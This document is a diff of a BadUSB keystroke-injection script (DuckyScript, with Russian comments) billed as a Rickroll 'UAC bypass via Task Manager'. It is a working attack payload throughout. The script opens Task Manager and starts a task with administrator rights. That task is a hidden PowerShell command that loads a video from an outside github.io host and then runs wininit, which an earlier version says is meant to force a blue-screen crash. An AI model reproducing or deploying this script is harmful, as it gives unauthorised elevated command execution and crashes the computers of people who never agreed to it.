@@ -1,32 +1,26 @@
-REM Title: Rickroll+BSOD (UAC Bypass via Taskmgr)
-REM Target: Windows 10/11 (пользователь должен быть в группе администраторов)
-REM Примечание: wininit на Win11 часто не приводит к синему экрану, скрипт может просто воспроизвести видео
-
+REM Title: Rickroll (UAC Bypass via Taskmgr)
 DELAY 1000
 
-REM === 1. Использование диспетчера задач для обхода UAC и получения прав администратора ===
+REM 1. Открываем диспетчер задач через Win+R
 GUI r
 DELAY 500
 STRING taskmgr
 ENTER
 DELAY 1500
 
-REM Открываем "Файл -> Новая задача"
+REM 2. Через меню "Файл" создаем новую задачу
 ALT f
 DELAY 300
 n
 DELAY 500
-STRING cmd
+
+REM 3. Вводим команду (здесь напрямую выполняется ваша исходная команда PowerShell)
+STRING powershell -w hidden "start https://H4K0N42.github.io/nggyu/video.webm; timeout /NOBREAK /t 20; wininit"
 DELAY 300
 
-REM Переходим к флажку "Создать задачу с правами администратора" и ставим его
+REM 4. Переходим по Tab к флажку "Создать задачу с правами администратора" и отмечаем его
 TAB
 DELAY 200
 SPACE
 DELAY 200
-ENTER
-DELAY 1000
-
-REM === 2. Выполнение исходной команды в cmd с правами администратора ===
-STRING powershell -w hidden "start https://H4K0N42.github.io/nggyu/video.webm; timeout /NOBREAK /t 20; wininit"
 ENTER
